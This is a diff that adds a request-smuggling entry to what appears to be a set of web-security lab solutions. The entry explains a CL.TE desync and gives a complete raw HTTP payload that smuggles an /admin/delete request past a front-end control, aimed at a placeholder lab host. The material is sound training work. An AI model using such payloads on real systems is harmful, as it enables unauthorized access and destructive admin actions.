@@ -125,3 +125,31 @@ temp-forgot-password-token=STOLEN-TOKEN
 ```
 
 ---
+
+## Request smuggling
+
+### Exploiting HTTP request smuggling to bypass front-end security controls, CL.TE vulnerability
+
+**Methodology:** The front-end uses `Content-Length` and the back-end uses `Transfer-Encoding: chunked` (CL.TE). The chunked body is terminated early with `0`, so the back-end treats the rest as the start of a new request — smuggling a request to `/admin`, which the front-end never sees and so never blocks. The back-end requires `Host: localhost`, so the smuggled request is padded with its own `Content-Length` to swallow the next request's headers and avoid a conflicting Host.
+
+**Payload(s):**
+
+Send twice (second request completes the smuggled one), deletes carlos:
+```
+POST / HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 139
+Transfer-Encoding: chunked
+
+0
+
+GET /admin/delete?username=carlos HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 10
+
+x=
+```
+
+---
